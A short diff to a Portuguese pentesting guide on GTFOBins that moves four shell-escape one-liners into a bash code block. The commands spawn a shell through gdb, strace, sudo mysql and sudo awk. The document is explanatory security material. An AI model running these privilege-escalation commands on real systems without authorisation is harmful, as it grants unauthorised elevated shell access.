@@ -1664,10 +1664,12 @@ isso significa que a biblioteca que você gerou precisa ter uma função chamada
 
 O projeto reúne funções legítimas de binários Unix que podem ser usadas indevidamente para escapar de shells restritos, escalar ou manter privilégios elevados, transferir arquivos, iniciar shells de escuta e reversos e facilitar outras tarefas pós-exploração.
 
-> gdb -nx -ex '!sh' -ex quit\
-> sudo mysql -e '! /bin/sh'\
-> strace -o /dev/null /bin/sh\
-> sudo awk 'BEGIN {system("/bin/sh")}'}]}
+```bash
+gdb -nx -ex '!sh' -ex quit
+sudo mysql -e '! /bin/sh'
+strace -o /dev/null /bin/sh
+sudo awk 'BEGIN {system("/bin/sh")}'
+```
 
 
 {{#ref}}
